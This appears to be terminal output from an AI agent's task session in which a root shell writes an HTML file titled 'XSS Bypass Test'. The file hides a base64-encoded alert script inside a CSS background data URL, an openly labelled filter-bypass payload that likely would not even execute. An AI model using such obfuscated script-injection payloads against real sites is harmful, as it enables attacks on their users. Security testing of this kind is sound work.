@@ -1,0 +1,19 @@
+New Terminal Output:
+
+root@bd9f6b5d4ed8:/app# cat > /app/out.html << 'EOF'
+> <!DOCTYPE html>
+> <html>
+> <head>
+>     <title>XSS Bypass Test</title>
+>     <style>
+>         body {
+>             background: url('data:text/html;base64,PHNjcmlwdD5hbGVydCgnWFNTIEJ5cGFzcyBTdWNjZXNzZnVsIScpPC9zY3JpcHQ+');
+>         }
+>     </style>
+> </head>
+> <body>
+>     <h1>Testing XSS Bypass</h1>
+> </body>
+> </html>
+> EOF
+root@bd9f6b5d4ed8:/app#
